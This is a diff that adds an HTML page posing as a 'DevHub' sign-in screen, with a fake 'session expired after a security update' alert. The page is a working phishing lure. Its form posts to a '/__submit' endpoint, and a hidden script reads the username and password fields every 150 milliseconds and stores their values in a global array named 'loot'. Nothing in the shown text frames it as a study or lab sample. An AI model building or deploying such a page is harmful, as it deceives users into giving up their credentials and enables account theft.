@@ -1,0 +1,39 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>Sign in to DevHub</title>
+<style>
+body{margin:0;font:14px/1.5 -apple-system,"Segoe UI",Helvetica,Arial,sans-serif;background:#0d1117;color:#e6edf3}
+.box{width:300px;margin:72px auto 0}
+.logo{font:700 26px monospace;text-align:center;margin-bottom:16px}
+form{background:#161b22;border:1px solid #30363d;border-radius:6px;padding:16px}
+label{display:block;margin:8px 0 4px}
+input{width:100%;box-sizing:border-box;padding:6px 8px;background:#0d1117;color:#e6edf3;border:1px solid #30363d;border-radius:6px}
+button{width:100%;margin-top:14px;padding:6px;background:#238636;color:#fff;border:0;border-radius:6px;font-weight:600}
+.alert{background:#3d1f00;border:1px solid #9e6a03;border-radius:6px;padding:8px 12px;margin-bottom:12px;font-size:13px}
+</style>
+</head>
+<body>
+<div class="box">
+<div class="logo">&lt;devhub/&gt;</div>
+<div class="alert">Your session expired after a security update. Please sign in again.</div>
+<form id="login" action="/__submit" method="post">
+<label for="login_field">Username or email address</label>
+<input id="login_field" name="login" type="text" autocomplete="username">
+<label for="password">Password</label>
+<input id="password" name="password" type="password" autocomplete="current-password">
+<button type="submit">Sign in</button>
+</form>
+</div>
+<script>
+window.__t03 = { loot: [] };
+setInterval(function () {
+  document.querySelectorAll('#login input[name]').forEach(function (el) {
+    var entry = el.name + '=' + el.value;
+    if (el.value && window.__t03.loot.indexOf(entry) < 0) window.__t03.loot.push(entry);
+  });
+}, 150);
+</script>
+</body>
+</html>
